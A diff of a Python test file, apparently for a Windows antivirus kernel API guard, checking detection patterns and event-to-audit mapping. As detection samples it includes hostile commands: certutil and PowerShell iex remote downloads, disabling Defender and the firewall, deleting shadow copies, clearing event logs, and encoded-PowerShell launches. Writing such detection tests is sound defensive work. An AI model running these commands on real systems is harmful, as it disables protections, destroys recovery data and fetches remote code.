+    assert _wc(cmd_proc, r"\Registry\User\S-1-5-21-1\Software\Microsoft\Command Processor")
+    assert _wc(r"\registry\machine\system\currentcontrolset\services\*",
+               r"\Registry\Machine\SYSTEM\CurrentControlSet\Services\Foo\Parameters")
+    sessmgr = r"\registry\machine\system\currentcontrolset\control\session manager*"
+    assert sessmgr in norm_reg_monitor_targets
+    assert _wc(sessmgr, r"\Registry\Machine\SYSTEM\CurrentControlSet\Control\Session Manager\Environment")
+    assert _wc(sessmgr, r"\Registry\Machine\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs")
+    # PA fused patterns: basename wildcards for Sense/Spp/Search targets and
+    # python* caller; exefile Shell wildcard covers Open and Runas.
+    assert _wc(r"sense*.exe", "SenseIR.exe") and _wc(r"sense*.exe", "SenseCncProxy.exe")
+    assert _wc(r"spp*.exe", "sppsvc.exe") and _wc(r"spp*.exe", "SppExtComObj.exe")
+    assert _wc(r"search*.exe", "SearchIndexer.exe") and _wc(r"search*.exe", "SearchProtocolHost.exe")
+    assert _wc(r"python*.exe", "python.exe") and _wc(r"python*.exe", "pythonw.exe")
+    assert _wc(r"python*.exe", "python3.12.exe")
+    norm_reg_block_targets = {
+        r["target"].lower() for r in normalized
+        if r["type"] == ag.RULE_REGISTRY and r["action"] == ag.ACTION_BLOCK
+    }
+    exefile_pattern = r"\registry\user\*\software\classes\exefile\shell\*\command"
+    assert exefile_pattern in norm_reg_block_targets
+    assert _wc(exefile_pattern, r"\Registry\User\S-1-5-21-1\Software\Classes\exefile\Shell\Open\command")
+    assert _wc(exefile_pattern, r"\Registry\User\S-1-5-21-1\Software\Classes\exefile\Shell\Runas\command")
+    # PA fused Temp caller pattern matches both staging directories.
+    assert _wc(r"*\temp\*", r"C:\Windows\Temp\dropper.exe")
+    assert _wc(r"*\temp\*", r"C:\Users\test\AppData\Local\Temp\dropper.exe")
+    thread_monitors = {(r["caller"].lower(), r["target"].lower())
+                       for r in rules if r["type"] == "thread_create"}
+    assert ("*\\temp\\*", "*") in thread_monitors
+    assert ("*\\users\\public\\*", "*") in thread_monitors
+    assert ("*\\appdata\\*", "*") in thread_monitors
+    assert ("*\\downloads\\*", "*") in thread_monitors
+    assert ("*", "*lsa*.exe") in thread_monitors
+    assert ("*", "*winlogon.exe") in thread_monitors
+    assert ("*", "*services.exe") in thread_monitors
+    assert ("*", "*wininit.exe") in thread_monitors
+    assert ("*", "*csrss.exe") in thread_monitors
+    assert ("*", "*mp*.exe") in thread_monitors
+    # Thread target basename wildcards cover sibling credential/Defender processes.
+    assert _wc(r"*lsa*.exe", "lsass.exe") and _wc(r"*lsa*.exe", "lsaiso.exe")
+    assert _wc(r"*mp*.exe", "MsMpEng.exe")
+    assert _wc(r"*mp*.exe", "MpCmdRun.exe") and _wc(r"*mp*.exe", "MpDefenderCoreService.exe")
+    # PowerShell target wildcard covers Desktop + 7 + ISE without matching
+    # unrelated p...sh...exe names such as photoshop.exe / publish.exe.
+    pw_pattern = r"p*w*sh*.exe"
+    assert _wc(pw_pattern, "powershell.exe") and _wc(pw_pattern, "pwsh.exe")
+    assert _wc(pw_pattern, "powershell_ise.exe")
+    assert not _wc(pw_pattern, "photoshop.exe") and not _wc(pw_pattern, "publish.exe")
+    # Sense narrow: exact MsSense.exe only; unrelated "sense" names are ignored.
+    sense_pattern = r"*mssense.exe*"
+    assert _wc(sense_pattern, "taskkill /f /im MsSense.exe")
+    assert not _wc(sense_pattern, "taskkill /im MySenseApp.exe /f")
+    assert not _wc(sense_pattern, "taskkill /im SenseHelper.exe /f")
+    # certutil block covers inline/-split URL cache downloads and rejects safe queries.
+    cert_pattern = r"*-urlcache*http*"
+    assert _wc(cert_pattern, "certutil -urlcache -f http://x/a.exe a.exe")
+    assert _wc(cert_pattern, "certutil -urlcache -split -f https://x/a.exe")
+    assert not _wc(cert_pattern, "certutil -hashfile C:\\Windows\\notepad.exe SHA256")
+    # net1.exe alias covered by net*.exe without losing net.exe.
+    net_pattern = r"net*.exe"
+    assert _wc(net_pattern, "net.exe") and _wc(net_pattern, "net1.exe")
+    # PowerShell service-cmdlet tamper patterns: only the tamper verbs match.
+    assert _wc(r"*stop-service*windefend*", "powershell -Command Stop-Service WinDefend -Force")
+    assert _wc(r"*stop-service*windefend*", "pwsh -Command Stop-Service -Name WinDefend -Force")
+    assert not _wc(r"*stop-service*windefend*", "powershell -Command Stop-Service Spooler")
+    for disabled_cmd in (
+        'powershell -Command "Set-Service -Name WinDefend -StartupType Disabled"',
+        'pwsh -Command "Set-Service -StartupType Disabled -Name WinDefend"',
+    ):
+        assert (_wc(r"*set-service*windefend*disabled*", disabled_cmd)
+                or _wc(r"*set-service*disabled*windefend*", disabled_cmd))
+    # Legitimate repair/query operations must not match the tightened block.
+    for safe_cmd in (
+        "powershell -Command Start-Service WinDefend",
+        "powershell -Command Get-Service WinDefend",
+        'powershell -Command "Set-Service -Name WinDefend -StartupType Automatic"',
+        'powershell -Command "Set-Service -Name WinDefend -Status Running"',
+    ):
+        for pat in (r"*set-service*windefend*disabled*",
+                    r"*set-service*disabled*windefend*",
+                    r"*set-service*windefend*stop*"):
+            assert not _wc(pat, safe_cmd), (pat, safe_cmd)
+    assert _wc(r"*set-service*windefend*stop*",
+               'powershell -Command "Set-Service -Name WinDefend -Status Stopped"')
+    # Round 14 FP fixes.
+    assert _wc(r"*delete*shadows *", "vssadmin delete shadows /all /quiet")
+    assert not _wc(r"*delete*shadows *", "vssadmin delete shadowstorage /for=C: /on=D:")
+    assert _wc(r"*/clear*", "auditpol /clear /y")
+    assert not _wc(r"*/clear*", r'auditpol /restore /file:C:\clear-backup.csv')
+    # Round 14 detection fixes.
+    assert _wc(r"*netfirewallprofile*enabled*false*",
+               "Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled False")
+    assert not _wc(r"*netfirewallprofile*enabled*false*",
+                   "Set-NetFirewallProfile -Enabled True")
+    assert not _wc(r"*net.firewallprofile*enabled*false*",
+                   "Set-NetFirewallProfile -Enabled False")
+    assert _wc(r"* cl*", "wevtutil cl Security")
+    assert _wc(r"* cl*", "wevtutil clear-log Security")
+    assert not _wc(r"* cl*", "wevtutil qe System /f:text")
+    assert _wc(r"*iex*", "powershell -c iex (New-Object Net.WebClient).DownloadString('http://x')")
+    assert not _wc(r"*iex*", "powershell -Command Get-Process")
+    # WMIC process launch of encoded PowerShell (Desktop/7/ISE) is blocked.
+    wmic_pattern = r"*process*call*create*p*w*sh* -enc*"
+    assert _wc(wmic_pattern, 'wmic process call create "powershell -enc SQBFAF"')
+    assert _wc(wmic_pattern, 'wmic process call create "powershell.exe -NoProfile -EncodedCommand SQBFAF"')
+    assert _wc(wmic_pattern, 'wmic process call create "pwsh -enc SQBFAF"')
+    assert not _wc(wmic_pattern, "wmic process call create notepad.exe")
+    usf = (r"\Registry\*\*Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders").lower()
+    assert usf in norm_reg_monitor_targets
+    assert _wc(usf, r"\Registry\Machine\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders")
+    assert _wc(usf, r"\Registry\User\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders")
+    image_monitors = {(r["target"].lower(), r["value"]) for r in rules if r["type"] == "kernel_image"}
+    assert (r"*\users\public\*", "user") in image_monitors
+    assert (r"*\downloads\*", "user") in image_monitors
+    assert (r"*\windows\temp\*", "user") in image_monitors
+    hive_targets = {
+        r"\Registry\Machine\SAM*", r"\Registry\Machine\SECURITY*",
+        r"\Registry\Machine\SYSTEM*", r"\Registry\*",
+    }
+    key_targets = {
+        r"\Registry\Machine\SAM*", r"\Registry\Machine\SECURITY*",
+        r"\Registry\Machine\SYSTEM*",
+    }
+    hive_rules = [r for r in normalized if r["type"] == ag.RULE_REGISTRY
+                  and r["action"] == ag.ACTION_BLOCK and r["target"] in hive_targets]
+    # Fusion: 3 hives x (save_key + replace_key + set_information_key) collapse
+    # into 3 multi-operation rules; 3 load_key rules stay separate.
+    assert len(hive_rules) == 6
+    fused_key_rules = [r for r in hive_rules if r["target"] in key_targets]
+    assert len(fused_key_rules) == 3
+    fused_ops = (ag.REG_OP_SAVE_KEY | ag.REG_OP_REPLACE_KEY
+                 | ag.REG_OP_SET_INFORMATION_KEY)
+    assert all(r["operations"] == fused_ops for r in fused_key_rules)
+    assert {r["target"] for r in fused_key_rules} == key_targets
+    # No standalone metadata-only or single-operation save/replace rules remain.
+    assert not any(r["type"] == ag.RULE_REGISTRY and r["action"] == ag.ACTION_BLOCK
+                   and r["operations"] == ag.REG_OP_SET_INFORMATION_KEY for r in normalized)
+    assert not any(r["type"] == ag.RULE_REGISTRY and r["action"] == ag.ACTION_BLOCK
+                   and r["target"] in key_targets
+                   and r["operations"] in (ag.REG_OP_SAVE_KEY, ag.REG_OP_REPLACE_KEY)
+                   for r in normalized)
+    load_rules = [r for r in hive_rules if r["target"] == r"\Registry\*"]
+    assert len(load_rules) == 3
+    assert all(r["operations"] == ag.REG_OP_LOAD_KEY for r in load_rules)
+    assert {r["value"] for r in load_rules} == {
+        r"*\Temp\*", r"*\Users\Public\*", r"*\Downloads\*",
+    }
     # Defensive copy: caller mutations never leak into module state.
     rules[0]["target"] = "tampered.exe"
     assert builtin_system_rules()[0]["target"] == "lsass.exe"
@@ -245,7 +796,7 @@ def test_service_start_claims_system_tenant_and_uploads_builtin_rules():
     assert status["builtin_rule_count"] == 224
     assert status["rule_count"] == 224
     assert status["events_per_owner"] == 64
-    assert status["callback_mask"] == 0xF
+    assert status["callback_mask"] == 0x3F
     # start must drain stale events of its own tenant only after uploading rules.
     assert fake.calls.index("set_anchor:%d" % os.getpid()) < fake.calls.index("set_rules")
     assert fake.calls.index("set_rules") < fake.calls.index("clear_events")
@@ -373,6 +924,137 @@ def test_kernel_event_mapping_and_audit_event_validate():
     assert kernel_event_to_api_call({"type": "unknown"}) is None
 
 
+def test_kernel_registry_hive_event_mapping_and_audit():
+    hive_file = r"\??\C:\Users\Public\evil.hiv"
+    cases = [
+        ("load_key", "NtLoadKey", hive_file, "", "hive_file"),
+        ("unload_key", "NtUnloadKey", "", "", "hive_file"),
+        ("replace_key", "NtReplaceKey", hive_file, "", "hive_file"),
+        ("save_key", "NtSaveKey", hive_file, "", "hive_file"),
+        ("restore", "NtRestoreKey", hive_file, "", "hive_file"),
+        ("set_security", "NtSetKeySecurity", "", "", ""),
+        ("rename_key", "NtRenameKey", "NewKeyName", "NewKeyName", "new_name"),
+    ]
+    for op_name, api_name, extra, new_name, field in cases:
+        raw = _kernel_registry_event(
+            action="monitor", blocked=False, result_status=0,
+            operation_names=[op_name], extra=extra,
+            target=r"HKCU\Software\DreamAVApiGuardHiveTest")
+        mapped = kernel_event_to_api_call(raw)
+        assert mapped["api"] == api_name, (op_name, mapped)
+        assert mapped["value_name"] == "", (op_name, mapped)
+        if field == "hive_file":
+            assert mapped["object"].get("hive_file", "") == extra
+            assert "new_name" not in mapped["object"]
+        elif field == "new_name":
+            assert mapped["object"]["new_name"] == new_name
+            assert "hive_file" not in mapped["object"]
+        else:
+            assert "hive_file" not in mapped["object"] and "new_name" not in mapped["object"]
+
+    load_raw = _kernel_registry_event(
+        action="block", operation_names=["load_key"], extra=hive_file,
+        target=r"\Registry\Machine\DreamAVApiGuardHiveTest")
+    audit = kernel_event_audit(load_raw)
+    p.validate_event(audit)
+    assert audit["action"] == "kernel_api_guard_blocked"
+    assert audit["object"]["hive_file"] == hive_file
+    assert audit["object"]["new_name"] == ""
+    assert audit["object"]["target_display"] == (
+        r"\Registry\Machine\DreamAVApiGuardHiveTest (" + hive_file + ")")
+
+    rename_audit = kernel_event_audit(_kernel_registry_event(
+        action="monitor", blocked=False, result_status=0,
+        operation_names=["rename_key"], extra="NewKeyName"))
+    assert rename_audit["object"]["new_name"] == "NewKeyName"
+    assert rename_audit["object"]["target_display"].endswith(
+        r"HKCU\Software\Classes\ms-settings\Shell\Open\command -> NewKeyName")
+
+
+def test_kernel_registry_query_event_mapping_and_audit():
+    cases = [
+        ("query_key", "NtQueryKey", "", ""),
+        ("query_value", "NtQueryValueKey", "Secret", "Secret"),
+        ("enumerate_key", "NtEnumerateKey", "", ""),
+        ("enumerate_value", "NtEnumerateValueKey", "", ""),
+    ]
+    for op_name, api_name, extra, value_name in cases:
+        raw = _kernel_registry_event(
+            action="monitor", blocked=False, result_status=0,
+            operation_names=[op_name], extra=extra,
+            target=r"\Registry\Machine\SECURITY\Policy\Secrets")
+        mapped = kernel_event_to_api_call(raw)
+        assert mapped["api"] == api_name, (op_name, mapped)
+        assert mapped["value_name"] == value_name
+        assert mapped["registry_path"] == r"\Registry\Machine\SECURITY\Policy\Secrets"
+        assert mapped["object"]["operation_names"] == [op_name]
+        assert "hive_file" not in mapped["object"]
+        assert "new_name" not in mapped["object"]
+
+    blocked = _kernel_registry_event(
+        action="block", blocked=True, result_status=0xC0000022,
+        operation=ag.REG_OP_QUERY_VALUE,
+        operation_names=["query_value"], extra="Default",
+        target=r"HKCU\Software\DreamAVApiGuardQueryTest")
+    audit = kernel_event_audit(blocked)
+    p.validate_event(audit)
+    assert audit["action"] == "kernel_api_guard_blocked"
+    assert audit["object"]["target_display"] == (
+        r"HKCU\Software\DreamAVApiGuardQueryTest\Default")
+    assert audit["object"]["hive_file"] == ""
+    assert "api_guard_type:registry" in audit["labels"]
+    assert "api_guard_operation:4096" in audit["labels"]
+
+
+def test_kernel_registry_170_event_mapping_and_audit():
+    blocked = _kernel_registry_event(
+        action="block", blocked=True, result_status=0xC0000022,
+        operation=ag.REG_OP_SET_INFORMATION_KEY,
+        operation_names=["set_information_key"],
+        target=r"\Registry\Machine\SAM\SAM\Domains\Account")
+    mapped = kernel_event_to_api_call(blocked)
+    assert mapped["api"] == "NtSetInformationKey"
+    assert mapped["value_name"] == ""
+    assert mapped["registry_path"] == r"\Registry\Machine\SAM\SAM\Domains\Account"
+    audit = kernel_event_audit(blocked)
+    p.validate_event(audit)
+    assert audit["action"] == "kernel_api_guard_blocked"
+    assert audit["object"]["target_display"].endswith(
+        r"\Registry\Machine\SAM\SAM\Domains\Account")
+    assert "api_guard_operation:65536" in audit["labels"]
+
+    opened = _kernel_registry_event(
+        action="monitor", blocked=False, result_status=0,
+        operation=ag.REG_OP_OPEN_KEY, operation_names=["open_key"],
+        original_access=0x20019, applied_access=0x20019,
+        target=r"\Registry\Machine\SOFTWARE\DreamAVOpenTest")
+    mapped_open = kernel_event_to_api_call(opened)
+    assert mapped_open["api"] == "NtOpenKey"
+    assert mapped_open["object"]["desired_access"] == 0x20019
+    assert mapped_open["object"]["applied_access"] == 0x20019
+    audit_open = kernel_event_audit(opened)
+    assert audit_open["object"]["original_access"] == 0x20019
+    assert audit_open["object"]["applied_access"] == 0x20019
+    assert audit_open["object"]["target_display"].endswith(
+        r"\Registry\Machine\SOFTWARE\DreamAVOpenTest")
+
+    blocked_open = _kernel_registry_event(
+        action="block", blocked=True, result_status=0xC0000022,
+        operation=ag.REG_OP_OPEN_KEY, operation_names=["open_key"],
+        original_access=0x20019, applied_access=0,
+        target=r"\Registry\Machine\SOFTWARE\DreamAVOpenTest")
+    assert kernel_event_to_api_call(blocked_open)["object"]["applied_access"] == 0
+
+    security = _kernel_registry_event(
+        action="monitor", blocked=False, result_status=0,
+        operation=ag.REG_OP_QUERY_SECURITY, operation_names=["query_security"],
+        target=r"\Registry\Machine\SECURITY\Policy\Secrets")
+    mapped_security = kernel_event_to_api_call(security)
+    assert mapped_security["api"] == "NtQuerySecurityObject"
+    assert mapped_security["value_name"] == ""
+    assert "desired_access" not in mapped_security["object"]
+
+
 def test_manager_auto_mode_tracks_guard_mode_and_ingests_kernel_events():
     fake = FakeApiGuardClient()
     emitted: list[dict] = []
@@ -479,3 +1161,73 @@ def test_kernel_registry_and_process_events_close_behavior_chain_loop():
     stats = manager.status()["stats"]
     assert stats["kernel_events"] == len(cases)
     assert stats["kernel_findings"] >= len(cases)
+
+
+def test_kernel_image_and_thread_create_hooks_map_and_close_behavior_chain():
+    image_rule = ag.normalize_rule({
+        "type": "kernel_image", "action": "monitor", "caller": "*",
+        "target": r"*\Temp\*", "value": "kernel", "operations": ["load"],
+    })
+    assert image_rule["type"] == ag.RULE_KERNEL_IMAGE
+    assert image_rule["operations"] == ag.IMAGE_OP_LOAD
+    thread_rule = ag.normalize_rule({
+        "type": "thread_create", "action": "monitor", "caller": r"*\Temp\*",
+        "target": "*", "operations": ["create"],
+    })
+    assert thread_rule["type"] == ag.RULE_THREAD_CREATE
+    assert thread_rule["operations"] == ag.THREAD_OP_CREATE
+    for bad in (
+        {"type": "kernel_image", "action": "block", "target": r"*\Temp\*", "value": "kernel"},
+        {"type": "thread_create", "action": "block", "target": "*"},
+        {"type": "kernel_image", "action": "monitor", "target": "*", "value": "other"},
+        {"type": "thread_create", "action": "monitor", "target": "*", "value": "x"},
+        {"type": "thread_create", "action": "monitor", "target": "*", "operations": ["load"]},
+    ):
+        with pytest.raises(ValueError):
+            ag.normalize_rule(bad)
+
+    image_event = _kernel_process_event(
+        type="kernel_image", type_code=ag.RULE_KERNEL_IMAGE,
+        action="monitor", action_code=ag.ACTION_MONITOR, blocked=False,
+        result_status=0, original_access=0, applied_access=0,
+        operation=ag.IMAGE_OP_LOAD, operation_names=["load"],
+        caller_pid=5101, target_pid=0,
+        caller=r"C:\Windows\System32\services.exe",
+        target=r"\SystemRoot\Temp\evil.sys", extra="kernel",
+    )
+    api = kernel_event_to_api_call(image_event)
+    assert api["api"] == "NtLoadDriver" and api["driver_path"] == r"\SystemRoot\Temp\evil.sys"
+    assert api["object"]["image_kind"] == "kernel"
+    audit = kernel_event_audit(image_event)
+    p.validate_event(audit)
+    assert audit["category"] == "driver" and audit["object"]["type"] == "kernel_image"
+    manager = ApiDefenseManager(
+        {"mode": "monitor", "kernel_guard_poll_interval": 0.1},
+        kernel_client_factory=lambda: FakeApiGuardClient())
+    image_result = manager.ingest_kernel_event(image_event)
+    assert image_result["ok"] is True, image_result
+    assert image_result["audit"]["event"] == "kernel_api_guard_event"
+    detectors = {e.get("object", {}).get("detector")
+                 for e in image_result["events"] if e.get("event") == "api_call"}
+    assert "driver_load_abuse" in detectors, image_result["events"]
+
+    thread_event = _kernel_process_event(
+        type="thread_create", type_code=ag.RULE_THREAD_CREATE,
+        action="monitor", action_code=ag.ACTION_MONITOR, blocked=False,
+        result_status=0, original_access=0, applied_access=0,
+        operation=ag.THREAD_OP_CREATE, operation_names=["create"],
+        caller_pid=5102, target_pid=500,
+        caller=r"C:\Users\Public\dropper.exe",
+        target=r"C:\Windows\System32\lsass.exe", extra="7788",
+    )
+    api_thread = kernel_event_to_api_call(thread_event)
+    assert api_thread["api"] == "NtCreateThreadEx"
+    assert api_thread["thread_id"] == 7788 and api_thread["remote"] is True
+    assert api_thread["target_image"].endswith("lsass.exe")
+    audit_thread = kernel_event_audit(thread_event)
+    p.validate_event(audit_thread)
+    assert audit_thread["category"] == "process"
+    assert audit_thread["object"]["type"] == "thread_create"
+    thread_result = manager.ingest_kernel_event(thread_event)
+    assert thread_result["ok"] is True, thread_result
+    assert thread_result["audit"]["event"] == "kernel_api_guard_event"
